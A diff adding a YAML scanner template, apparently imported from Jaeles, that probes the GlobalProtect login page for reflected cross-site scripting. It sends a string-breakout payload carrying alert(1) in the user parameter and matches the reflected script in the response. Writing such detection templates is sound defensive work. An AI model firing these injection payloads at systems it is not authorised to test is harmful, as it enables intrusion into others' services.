@@ -1,0 +1,29 @@
+id: jaeles-global-project-xss-01
+name: Global Project XSS
+severity: medium
+tags:
+- common
+- xss
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /global-protect/login.esp?user=j%22;-alert(1)-%22x
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "var valueUser = \"j\";-alert(1)-\"x\";") || contains(body, "var valueUser = \"j\";-alert(1)-\"x\";"))
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
